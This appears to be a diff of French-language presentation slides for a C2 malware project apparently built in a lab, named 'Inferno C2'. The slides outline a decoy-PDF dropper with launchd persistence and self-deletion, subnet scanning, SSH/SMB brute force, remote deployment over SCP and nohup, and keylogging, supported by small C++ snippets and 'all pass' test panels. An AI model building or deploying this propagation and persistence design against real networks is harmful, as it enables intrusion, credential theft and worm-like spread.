+    <div class="glass-panel p-3.5 border border-[rgba(0,255,65,0.35)] bg-[rgba(4,12,7,0.85)] rounded-xl flex flex-col justify-between">
+      <h3 class="text-xs font-bold text-primary mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.2)] pb-1">
+        <span><i data-lucide="shield-check" class="w-3.5 h-3.5 text-primary inline mr-1"></i> Preuves de Tests Audités Stealth</span>
+        <span class="text-primary font-bold text-[10px]">ALL PASS ✓</span>
+      </h3>
+
+      <div class="grid grid-cols-2 gap-1.5 text-[9.5px]">
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">1. test_scanner_classification</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">2. test_inject_packet_roundtrip</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+          <span class="text-accent font-bold">3. test_inject_e2e (macOS)</span> <span class="text-accent font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+          <span class="text-warn font-bold">4. test_tcc_grant_packet</span> <span class="text-warn font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(168,85,247,0.08)] border border-[rgba(168,85,247,0.25)] text-white col-span-2 text-center">
+          <span class="text-purple-400 font-bold">5. test_shim_binary_exists &amp; packer_tests</span> <span class="text-purple-400 font-bold">✓ PASS</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 14 : CERCLE 9 — LA TRAHISON (NETWORK PROPAGATION & LATERAL MOVEMENT) ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-left font-mono space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête de Diapositive : Image Agrandie & Visible à côté du Titre du Cercle 9 -->
+  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
+    <div class="flex items-center gap-4">
+      <!-- Vignette d'image VRAIMENT GRANDE et bien visible (112px / 128px) du Cercle 9 -->
+      <div class="w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary overflow-hidden shrink-0 shadow-[0_0_40px_#00ff41]">
+        <img src="circle9.png" alt="9ème Cercle La Trahison" class="w-full h-full object-cover">
+      </div>
+      <div>
+        <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+          <i data-lucide="share-2" class="w-7 h-7 text-primary animate-pulse"></i> 9ème Cercle — La Trahison (Network Propagation &amp; Lateral Movement)
+        </h2>
+        <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Infection le long du Réseau &amp; Mouvement Latéral Auto-Répliqué (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span> &amp; <span class="text-accent">PROPAGATION.md</span>)</p>
+      </div>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // CIRCLE_9 :: TREACHERY_PROPAGATION
+    </span>
+  </div>
+
+  <!-- 1. TOUTE PREMIÈRE PLACE (TOP) : OBJECTIF CENTRAL DU CERCLE 9 (CARD GÉANTE & GRAND TEXTE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,229,255,0.5)] bg-[rgba(2,14,20,0.95)] rounded-2xl shadow-[0_0_30px_rgba(0,229,255,0.25)]">
+    <h3 class="text-base md:text-lg font-bold text-accent mb-2 flex items-center gap-2 uppercase tracking-wider border-b border-[rgba(0,229,255,0.3)] pb-1.5">
+      <i data-lucide="target" class="w-5 h-5 text-accent animate-pulse"></i> Objectif Central du Cercle 9
+    </h3>
+    <p class="text-sm md:text-base text-[#c6f6cb] leading-relaxed font-sans font-medium">
+      Automatiser le **Dropper &amp; Mouvement Latéral** sur le sous-réseau de l'hôte victime via la classe <code class="text-primary font-mono font-bold">Propagator</code>. Extraction du PDF leurre vers <code class="text-accent font-mono">~/Downloads/invoice.pdf</code> avec persistance <code class="text-accent font-mono">launchd plist</code> et effacement du wrapper. Découverte dynamique de réseau (<code class="text-primary font-mono font-bold">SCAN</code> via arp-scan/nmap/ping), brute-force SSH/SMB (<code class="text-primary font-mono font-bold">BRUTE</code>) et déploiement à distance (<code class="text-primary font-mono font-bold">DEPLOY</code> via SCP/SSH <code class="text-warn font-mono">nohup</code>). Contrainte de sécurité OPSEC : confinement strict au sous-réseau Docker <code class="text-purple-400 font-mono font-bold">172.17.0.0/16</code>.
+    </p>
+  </div>
+
+  <!-- 2. DEUXIÈME PLACE : HERO SCHÉMA DE PROPAGATION & MOVEMENT LATÉRAL (LATERAL MOVEMENT FLOW) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,255,65,0.5)] bg-[rgba(2,10,5,0.95)] rounded-2xl shadow-[0_0_35px_rgba(0,255,65,0.25)]">
+    <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+      <span><i data-lucide="workflow" class="w-5 h-5 text-primary inline mr-1.5"></i> Schéma du Pipeline de Propagation (Commands 0, 1, 2)</span>
+      <span class="text-xs text-accent font-mono">OPCODE :: PROPAGATE (0x0106)</span>
+    </h3>
+    
+    <!-- Visual Propagation Commands Flow Grid -->
+    <div class="grid grid-cols-1 md:grid-cols-4 gap-2.5 text-center font-mono mt-3">
+      
+      <div class="p-3 rounded-xl bg-[rgba(0,255,65,0.1)] border border-[rgba(0,255,65,0.4)]">
+        <i data-lucide="file-check" class="w-5 h-5 text-primary mx-auto mb-1"></i>
+        <div class="font-bold text-white text-xs mb-1">1. Dropper Leurre PDF</div>
+        <p class="text-[10.5px] text-[#b0e2b6] leading-tight">
+          Extraction leurre <code class="text-primary font-bold">invoice.pdf</code> ➔ Copie dylib <code class="text-white font-bold">.cache</code> ➔ Autostart launchd ➔ Self-delete
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(0,229,255,0.1)] border border-[rgba(0,229,255,0.4)]">
+        <i data-lucide="radar" class="w-5 h-5 text-accent mx-auto mb-1"></i>
+        <div class="font-bold text-accent text-xs mb-1">2. SCAN (Cmd 0)</div>
+        <p class="text-[10.5px] text-[#a0e2f5] leading-tight">
+          Découverte subnet <code class="text-accent font-bold">172.17.0.0/16</code> ➔ <code class="text-white font-bold">arp-scan / nmap -sn / ping loop</code>
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(255,183,0,0.1)] border border-[rgba(255,183,0,0.4)]">
+        <i data-lucide="key" class="w-5 h-5 text-warn mx-auto mb-1"></i>
+        <div class="font-bold text-warn text-xs mb-1">3. BRUTE (Cmd 1)</div>
+        <p class="text-[10.5px] text-[#f5e6a0] leading-tight">
+          Brute-force SSH/SMB ➔ Dictionnaire 6 paires d'identifiants + Passthrough mémoire
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(168,85,247,0.1)] border border-[rgba(168,85,247,0.4)]">
+        <i data-lucide="upload-cloud" class="w-5 h-5 text-purple-400 mx-auto mb-1"></i>
+        <div class="font-bold text-purple-300 text-xs mb-1">4. DEPLOY (Cmd 2)</div>
+        <p class="text-[10.5px] text-purple-200 leading-tight">
+          Upload SCP du binaire ➔ Exécution SSH distante avec <code class="text-purple-400 font-bold">nohup</code>
+        </p>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 3. TROISIÈME PLACE : CARD LISTE DES 5 COMPOSANTS DE PROPAGATION LIVRÉS (~1600 LOC) -->
+  <div class="max-w-5xl mx-auto w-full">
+    <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(4,14,8,0.95)] rounded-2xl shadow-[0_0_25px_rgba(0,255,65,0.2)]">
+      <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+        <span><i data-lucide="package-check" class="w-5 h-5 text-primary inline mr-1.5"></i> 5 Piliers du Mouvement Latéral &amp; Déploiement (~1600 LOC)</span>
+        <span class="text-xs md:text-sm text-accent font-bold">100% CONFORME ✓</span>
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2.5 text-xs md:text-sm text-white/95">
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-primary font-bold">Propagator.cpp</code> : Implémentation C++ des commandes `SCAN`, `BRUTE` et `DEPLOY`</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,229,255,0.06)] border border-[rgba(0,229,255,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-accent shrink-0"></i> <span><code class="text-accent font-bold">OPSEC Subnet Lock</code> : Restriction de sécurité stricte au sous-réseau `172.17.0.0/16`</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(255,183,0,0.06)] border border-[rgba(255,183,0,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-warn shrink-0"></i> <span><code class="text-warn font-bold">PropagationPanel.cpp</code> : Panneau GUI Qt6 avec boutons SCAN, BRUTE, DEPLOY &amp; logs</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(168,85,247,0.06)] border border-[rgba(168,85,247,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-purple-400 shrink-0"></i> <span><code class="text-purple-400 font-bold">Protocol Opcodes</code> : Paquets binaire `PROPAGATE` (0x0106) &amp; `PROPAGATE_RES` (0x0107)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)] col-span-1 md:col-span-2"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-[#a0cfa6] font-bold">Wrapper Dropper Cycle</code> : Décompression leurre PDF + Copie dylib cachée + Launchd persistence</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 4. QUATRIÈME PLACE : SNIPPETS COMPACTS (Gauche) + PREUVES DE TESTS (Droite) -->
+  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+    
+    <!-- Code Snippets Complete & Compacts avec Scroll Interne -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,229,255,0.35)] bg-[rgba(2,10,16,0.9)] rounded-xl">
+      <h3 class="text-xs font-bold text-accent mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,229,255,0.2)] pb-1">
+        <span><i data-lucide="code-2" class="w-3.5 h-3.5 text-accent inline mr-1"></i> Propagator Execution &amp; Packet Handling</span>
+        <span class="text-[9.5px] text-[#a0cfa6]">client/include/Propagator.hpp</span>
+      </h3>
+
+      <div class="space-y-1.5 max-h-[140px] overflow-auto custom-scrollbar pr-1">
+        <!-- Propagator Command Enum snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-accent mb-1">Enum des Commandes de Mouvement Latéral</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>enum class Command : uint8_t {
+    SCAN   = 0,   // Subnet discovery (172.17.0.0/16)
+    BRUTE  = 1,   // Credential guessing (SSH/SMB)
+    DEPLOY = 2    // Agent upload &amp; remote nohup
+};
+Result execute(Command cmd, const std::string&amp; target);</code></pre>
+        </div>
+
+        <!-- Serialized Packet Response snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-primary mb-1">Encapsulation Réponse (`PROPAGATE_RES`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>std::vector&lt;uint8_t&gt; payload;
+payload.push_back(result.success ? 1 : 0);
+uint16_t out_len = static_cast&lt;uint16_t&gt;(std::min(result.output.size(), 65535));
+payload.push_back((out_len &gt;&gt; 8) &amp; 0xFF); payload.push_back(out_len &amp; 0xFF);
+payload.insert(payload.end(), result.output.begin(), result.output.begin() + out_len);
+m_transport.sendPacket(Opcode::PROPAGATE_RES, payload);</code></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- Preuves de Tests Audités (5 Suites Validées) -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,255,65,0.35)] bg-[rgba(4,12,7,0.85)] rounded-xl flex flex-col justify-between">
+      <h3 class="text-xs font-bold text-primary mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.2)] pb-1">
+        <span><i data-lucide="shield-check" class="w-3.5 h-3.5 text-primary inline mr-1"></i> Preuves de Tests Audités Propagation</span>
+        <span class="text-primary font-bold text-[10px]">ALL PASS ✓</span>
+      </h3>
+
+      <div class="grid grid-cols-2 gap-1.5 text-[9.5px]">
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">1. PROPAGATE Opcode Serialization</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">2. PROPAGATE_RES Roundtrip</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+          <span class="text-accent font-bold">3. Subnet Lock (172.17.0.0/16)</span> <span class="text-accent font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+          <span class="text-warn font-bold">4. PropagationPanel Qt Signal</span> <span class="text-warn font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(168,85,247,0.08)] border border-[rgba(168,85,247,0.25)] text-white col-span-2 text-center">
+          <span class="text-purple-400 font-bold">5. End-to-End Lateral Movement Pipeline</span> <span class="text-purple-400 font-bold">✓ PASS</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 15 : DÉMONSTRATION DU SYSTÈME (0x:DEMO) ═══════════ -->
+<section data-background="#020403" class="slide-demo">
+<div class="relative z-10 max-w-6xl mx-auto text-center font-mono space-y-4 max-h-[680px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête avec Effet Déchiffrement Titre DÉMO -->
+  <div class="flex flex-col items-center justify-center space-y-1.5 pt-2">
+    <div class="flex items-center gap-3">
+      <i data-lucide="play-circle" class="w-9 h-9 text-primary animate-pulse"></i>
+      <!-- Titre Grand DÉMO avec animation Déchiffrement Bytecode -->
+      <h2 class="text-4xl md:text-5xl font-extrabold text-white tracking-widest font-sans drop-shadow-[0_0_25px_#00ff41]">
+        <span class="bytecode-scramble text-primary font-mono font-bold tracking-widest text-4xl md:text-5xl" data-scramble-text="DÉMO (0x:DEMO)">0x7F 0x41 0x8C 0x99</span>
+      </h2>
+    </div>
+    <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Démonstration d'Infiltration C2 Temps Réel &amp; Mouvement Latéral (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span>)</p>
+  </div>
+
+  <!-- Conteneur Vidéo Principal avec Overlay Flashing 0x:DEMO -->
+  <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(2,10,6,0.95)] rounded-2xl shadow-[0_0_40px_rgba(0,255,65,0.25)] relative overflow-hidden max-w-5xl mx-auto">
+    
+    <!-- En-tête HUD du Lecteur Vidéo avec Message Clignotant 0x:DEMO -->
+    <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.3)] pb-2 mb-3 px-2 text-xs">
+      <div class="flex items-center gap-2">
+        <span class="w-2.5 h-2.5 rounded-full bg-primary animate-ping"></span>
+        <span class="font-mono text-primary font-bold tracking-wider">// EXECUTION_STREAM :: SYSTEM_DEMONSTRATION</span>
+      </div>
+      
+      <!-- Flashing Overlay Badge 0x:DEMO -->
+      <div class="px-3 py-1 rounded bg-[rgba(0,255,65,0.18)] border border-primary font-mono text-xs text-primary font-bold tracking-widest animate-pulse shadow-[0_0_15px_#00ff41]">
+        ⚡ 0x:DEMO
+      </div>
+    </div>
+
+    <!-- Lecteur Vidéo HD hacker_demo_video.mp4 (Joué une seule fois, pas en boucle) -->
+    <div class="relative aspect-video w-full rounded-xl overflow-hidden border-2 border-[rgba(0,229,255,0.35)] bg-black shadow-[0_0_30px_rgba(0,229,255,0.2)] group">
+      <video id="demo-video-player" autoplay muted playsinline data-autoplay poster="hacker_monitor_screen.png" class="w-full h-full object-cover rounded-xl">
+        <source src="hacker_demo_video.mp4" type="video/mp4">
+        <img src="hacker_monitor_screen.png" alt="Démo Inferno C2" class="w-full h-full object-cover rounded-xl">
+      </video>
+
+      <!-- Message Flashing "0x:DEMO" superposé sur la vidéo -->
+      <div class="absolute top-4 right-4 pointer-events-none z-20">
+        <div class="bg-[rgba(2,14,8,0.85)] border-2 border-primary px-4 py-1.5 rounded-lg shadow-[0_0_25px_#00ff41] backdrop-blur-md animate-pulse">
+          <span class="font-mono text-base md:text-lg font-extrabold text-white tracking-widest flex items-center gap-2">
+            <span class="inline-block w-2.5 h-2.5 rounded-full bg-red-500 animate-ping"></span>
+            <span class="text-primary font-bold">0x:DEMO</span>
+          </span>
+        </div>
+      </div>
+
+      <div class="absolute inset-0 bg-gradient-to-t from-[#020403]/80 via-transparent to-transparent pointer-events-none"></div>
+    </div>
+
+    <!-- Footer descriptif du flux vidéo -->
+    <div class="grid grid-cols-1 md:grid-cols-3 gap-2.5 mt-3 text-center text-xs font-mono">
+      <div class="p-2 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+        <span class="text-primary font-bold">Étape 1</span> : Infiltration Leurre PDF &amp; Injection macOS/Win
+      </div>
+      <div class="p-2 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+        <span class="text-accent font-bold">Étape 2</span> : Surveillance GUI Qt6, Keylog &amp; Telemetry
+      </div>
+      <div class="p-2 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+        <span class="text-warn font-bold">Étape 3</span> : Mouvement Latéral &amp; Propagation Auto
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+</div></div>
+<script src="https://cdn.jsdelivr.net/npm/reveal.js@4.3.1/dist/reveal.js"></script>
+<script type="module" src="presentation.js"></script>
+</body>
+</html>
